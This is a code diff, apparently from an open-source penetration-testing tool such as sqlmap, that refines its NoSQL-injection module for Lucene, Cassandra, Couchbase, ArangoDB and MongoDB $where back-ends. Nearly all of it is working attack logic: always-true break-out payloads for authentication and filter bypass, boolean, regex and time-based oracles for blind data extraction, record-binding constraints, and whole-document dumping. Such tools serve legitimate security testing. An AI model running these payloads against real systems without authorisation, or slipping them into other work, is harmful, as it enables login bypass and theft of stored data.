@@ -78,7 +78,7 @@ VALUE_TAIL = "[\\s\\S]{%d}$"
 # Engines detectable through a syntax-breaking probe but lacking a clean substring oracle for blind
 # extraction (mapped from recognizable error-message fragments - not product names - to back-end name)
 ERROR_SIGNATURES = (
-    ("Cassandra", ("no viable alternative at input", "org.apache.cassandra", "com.datastax", "invalidrequestexception")),
+    ("Cassandra", ("no viable alternative at input", "mismatched character", "org.apache.cassandra", "com.datastax", "invalidrequestexception")),
     ("Redis", ("wrongtype operation", "err error compiling script", "err error running script", "@user_script", "replyerror")),
     ("Memcached", ("client_error bad", "server_error object too large")),
     ("InfluxDB", ("error parsing query", "unable to parse")),
@@ -515,9 +515,9 @@ def _detectES(place, parameter):
     # '*' (matches everything) vs a literal sentinel (matches nothing) is a cheap FIRST-PASS trigger,
     # but on its own it is NOT proof of injection: many search APIs treat '*' as a wildcard by design.
     # STRUCTURAL proof the value is parsed as a Lucene query_string (not used as a literal search term):
-    # boolean operators the parser evaluates - `(NOT (<rand> AND <rand>))` matches all, `(<rand> AND (NOT <rand>))`
+    # boolean operators the parser evaluates - `(* NOT (<rand> AND <rand>))` matches all (Note: nested NOT on its own matches nothing in Solr), `(<rand> AND (NOT <rand>))`
     # matches nothing - whereas a plain wildcard-search box treats both as a literal string (no divergence).
-    twin = lambda: tuple(_fetchValue(place, parameter, template % (NOSQL_SENTINEL, randomStr(10, lowercase=True))) for template in ("(NOT (%s AND %s))", "(%s AND (NOT %s))"))
+    twin = lambda: tuple(_fetchValue(place, parameter, template % (NOSQL_SENTINEL, randomStr(10, lowercase=True))) for template in ("(* NOT (%s AND %s))", "(%s AND (NOT %s))"))
     return _proven(lambda: _fetchValue(place, parameter, '*'), lambda: _fetchValue(place, parameter, NOSQL_SENTINEL), twin)
 
 def _detectCypher(place, parameter):
@@ -610,7 +610,7 @@ def _fingerprintLucene(place, parameter):
         # most commonly Elasticsearch, but Solr/OpenSearch/Lucene share the syntax)
         return "Lucene query_string-compatible back-end"
 
-def _constraint(place, parameter, eq='=', conj=" AND ", prefix="u.", quote=None):
+def _constraint(place, parameter, eq='=', conj=" AND ", prefix="u.", quote=None, segments=None):
     """Re-expresses sibling parameters as query constraints (field == parameter name) so extraction
     stays bound to the originally matched record. `prefix`/`eq`/`conj` adapt the per-dialect syntax
     (Cypher: 'u.'/'='/' AND '; AQL: 'u.'/'=='/' && '; $where JS: 'this.'/'=='/'&&'). `quote` overrides
@@ -618,7 +618,7 @@ def _constraint(place, parameter, eq='=', conj=" AND ", prefix="u.", quote=None)
 
     parts = []
 
-    for segment in conf.parameters[place].split(_delim(place)):
+    for segment in segments or conf.parameters[place].split(_delim(place)):
         if '=' not in segment:
             continue
         name, _, value = segment.partition('=')
@@ -636,6 +636,19 @@ def _constraint(place, parameter, eq='=', conj=" AND ", prefix="u.", quote=None)
         parts.append("%s%s%s'%s'" % (prefix, name, eq, literal))
 
     return (conj.join(parts) + conj) if parts else ""
+
+def _binding(place, parameter, holds, *args, **kwargs):
+    """Returns the constraint for which `holds` proves that it matches a record. Sibling parameters come first (e.g. they match
+    nothing in case of a wrong password), then the original value of the parameter itself, while an empty one means that there is none"""
+
+    value = _originalValue(place, parameter)
+    own = _constraint(place, None, *args, segments=["%s=%s" % (parameter, value)], **kwargs) if value else ""
+
+    for candidate in (_constraint(place, parameter, *args, **kwargs), own):
+        if candidate and holds(candidate):
+            return candidate
+
+    return ""
 
 def _confirm(place, parameter, truePayload, falsePayload):
     # disambiguates dialects that share the same break-out syntax by probing a dialect-specific
@@ -708,6 +721,7 @@ def _contentBit(fetchFn, value, trueModel, falseModel=None, retries=_NOSQL_RETRI
 def _timedResponse(place, parameter, payload):
     """Return (elapsed_seconds, usable) for a timing probe. `usable` is False for a transport failure or
     a blocked/error response, so a WAF-induced delay can never be read as a true timing bit."""
+    payload = payload.replace("__c", "_%s" % randomStr(lowercase=True))     # Note: server can keep the (JS) scope between the requests, where the used counter would prevent any further delay
     start = time.time()
     page = _fetchValue(place, parameter, payload)
     elapsed = time.time() - start
@@ -816,7 +830,13 @@ def _classChar(ordinal):
 
 def _klass(low, high):
     # a regexp character class spanning the codepoints [low, high] (single member when low == high)
-    return "[%s]" % _classChar(low) if low == high else "[%s-%s]" % (_classChar(low), _classChar(high))
+    retVal = ""
+
+    while low < high and _classChar(low) != chr(low):   # Note: escaped character at the start of a range is not supported by (newer) Lucene, where it is being taken as a separate character
+        retVal += _classChar(low)
+        low += 1
+
+    return "[%s%s]" % (retVal, _classChar(low) if low == high else "%s-%s" % (_classChar(low), _classChar(high)))
 
 def _propLiteral(name):
     return "'%s'" % name.replace("\\", "\\\\").replace("'", "\\'")
@@ -1106,6 +1126,7 @@ def _resolve(place, parameter, key):
                 # `bound=True` label would be false (the reviewer's P0-6). When `constraint` is empty the
                 # clause is just the predicate and bound=False, honestly marking the dump representative.
                 # never-matching regexp body = the FALSE model (bound identically to the extraction)
+                constraint = _binding(place, parameter, lambda _: _confirm(place, parameter, "%s' OR (%s'1'='1') OR '1'='2" % (NOSQL_SENTINEL, _), "%s' OR (%s'1'='2') OR '1'='2" % (NOSQL_SENTINEL, _)))
                 cbFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' OR (%sREGEXP_CONTAINS(%s, '^%s')) OR '1'='2" % (NOSQL_SENTINEL, constraint, field, NOSQL_SENTINEL)))
                 return Vector("Couchbase",
                               lambda value: _fetchValue(place, parameter, value),
@@ -1130,8 +1151,6 @@ def _resolve(place, parameter, key):
 
     template = _detectAQL(place, parameter)
     if template:
-        constraint = _constraint(place, parameter, "==", " && ")
-
         # ArangoDB AQL and MongoDB $where (server-side JavaScript) both satisfy the ' || '1'=='1
         # break-out; tell them apart by which regexp-match primitive holds - AQL '=~' or a JS /re/.test().
         # Attribute a back-end ONLY on a positive primitive; if NEITHER confirms, don't default to
@@ -1139,7 +1158,7 @@ def _resolve(place, parameter, key):
         aqlRegex = _confirm(place, parameter, "%s' || ('x' =~ '.') || '1'=='2" % NOSQL_SENTINEL, "%s' || ('x' =~ 'y') || '1'=='2" % NOSQL_SENTINEL)
         if not aqlRegex:
             if _confirm(place, parameter, "%s' || /./.test('x') || '1'=='2" % NOSQL_SENTINEL, "%s' || /y/.test('x') || '1'=='2" % NOSQL_SENTINEL):
-                bound = _constraint(place, parameter, "==", "&&", prefix="this.")
+                bound = _binding(place, parameter, lambda _: _confirm(place, parameter, "%s' || (%strue) || '1'=='2" % (NOSQL_SENTINEL, _), "%s' || (%sfalse) || '1'=='2" % (NOSQL_SENTINEL, _)), "==", "&&", prefix="this.")
                 whereTemplate = _fetchValue(place, parameter, "%s' || (%sthis.%s) || '1'=='2" % (NOSQL_SENTINEL, bound, key))
                 whereFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' || (%sthis.%s&&/%s/.test(this.%s)) || '1'=='2" % (NOSQL_SENTINEL, bound, key, NOSQL_SENTINEL, key)))
                 if whereFalse and _ratio(whereTemplate, whereFalse) >= UPPER_RATIO_BOUND:
@@ -1151,6 +1170,7 @@ def _resolve(place, parameter, key):
                               template=whereTemplate, bypass="' || '1'=='1", falseModel=whereFalse)
             return None
 
+        constraint = _binding(place, parameter, lambda _: _confirm(place, parameter, "%s' || (%strue) || '1'=='2" % (NOSQL_SENTINEL, _), "%s' || (%sfalse) || '1'=='2" % (NOSQL_SENTINEL, _)), "==", " && ")
         aqlFalse = _reproduced(lambda: _fetchValue(place, parameter, "%s' || (%s%s =~ '^%s') || '1'=='2" % (NOSQL_SENTINEL, constraint, field, NOSQL_SENTINEL)))
         return Vector("ArangoDB",
                       lambda value: _fetchValue(place, parameter, value),
@@ -1175,7 +1195,13 @@ def _resolve(place, parameter, key):
 
     threshold = _detectWhere(place, parameter)
     if threshold is not None:
-        bound = _constraint(place, parameter, "==", "&&", prefix="d.")
+        def holds(constraint):
+            try:
+                return _timedBit(place, parameter, _whereDelay("%strue" % constraint), threshold)
+            except InconclusiveError:
+                return False
+
+        bound = _binding(place, parameter, holds, "==", "&&", prefix="d.")
         # with no sibling constraint the $where busy-loop matches whichever document(s) the scan
         # reaches, so Object.keys(d)/String(d[k]) are not proven to come from ONE record -> representative
         return Vector("MongoDB ($where)", None, None, None,
@@ -1321,7 +1347,7 @@ def nosqlScan():
                 infoMsg = "%s parameter '%s' can be forced to always evaluate as true with '%s' (e.g. for authentication/filter bypass)" % (place, key, payload)
                 logger.info(infoMsg)
 
-            dumped = False
+            dumped, single = False, False
 
             # a named whole-document dump is preferred over the unnamed in-band table
             if vector.dump is not None:
@@ -1346,9 +1372,9 @@ def nosqlScan():
                     header = "documents" if len(rows) != 1 else "document"
                     tag = (" [%s]" % "; ".join(status)) if status else " [COMPLETE]"
                     conf.dumper.singleString("NoSQL: %s parameter '%s' %s%s:\n%s" % (place, key, header, tag, _grid(columns, rows)))
-                    dumped = True
+                    dumped, single = True, len(rows) == 1
 
-            if not dumped and vector.template is not None:
+            if (not dumped or single) and vector.template is not None:
                 exposure = _inband(place, parameter, vector.template)
                 if exposure:
                     infoMsg = "the always-true payload returns additional records (in-band data exposure)"
@@ -1356,7 +1382,7 @@ def nosqlScan():
                     _dumpInband(place, key, exposure)
                     dumped = True
 
-            if vector.lengthValue is not None:
+            if vector.lengthValue is not None and not single:       # Note: already in the dumped document
                 # content extraction needs BOTH models: without a calibrated false model, classification
                 # would be one-sided (an unrelated usable page -> a fabricated false bit), so DISABLE
                 # extraction rather than risk corrupt data (the reviewer's invariant)
